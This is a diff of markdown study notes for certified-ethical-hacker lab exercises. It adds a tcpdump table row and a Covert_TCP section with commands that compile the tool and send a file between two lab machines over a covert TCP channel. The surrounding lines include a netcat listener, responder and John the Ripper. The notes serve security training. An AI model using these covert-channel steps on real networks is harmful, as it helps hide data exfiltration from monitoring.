@@ -198,6 +198,7 @@ nikto -h https://www.certifiedhacker.com -o Nikto_Scan_Results -F txt
 | Command | Note |
 |--|--|
 | `nc -nvlp 4444` | Listen on port 4444. |
+| `tcpdump -nvvx port 8888 -i lo` | Do tcpdump on port 8888. |
 
 - https://www.kali.org/tools/responder/
 - https://github.com/openwall/john
@@ -211,6 +212,39 @@ sudo responder -I eth0
 # Run John the Ripper and crack password.
 
 john hash.txt
+```
+
+### Covert Channels using Covert_TCP
+
+General step: compile `covert_tcp`
+```
+# Connect to Windows 11 by "smb://10.10.1.11"
+# Download from "CEH-Tools\CEHv12 Module 06 System Hacking\Covering Tracks Tools\Covert_TCP\covert_tcp.c"
+cc -o covert_tcp covert_tcp.c
+```
+
+In Ubuntu
+- Messages will not be monitored by `tcpdump`, but it is visible in Wiredshark.
+```bash
+# Run as "ubuntu"
+mkdir ~/Desktop/Receive
+cd ~/Desktop/Receive
+
+# Compile "covert_tcp" and run the following commands.
+sudo su
+./covert_tcp -dest 10.10.1.9 -source 10.10.1.13 -source_port 9999 -dest_port 8888 -server -file /home/ubuntu/Desktop/Receive/receive.txt
+```
+
+In Parrot Security
+```bash
+# Run as "attacker".
+mkdir ~/Desktop/Send
+cd ~/Desktop/Send
+echo "Secret Message" > message.txt
+
+# Compile "covert_tcp" and run the following commands.
+sudo su
+./covert_tcp -dest 10.10.1.9 -source 10.10.1.13 -source_port 8888 -dest_port 9999 -file /home/attacker/Desktop/Send/message.txt
 ```
 
 ## Windows
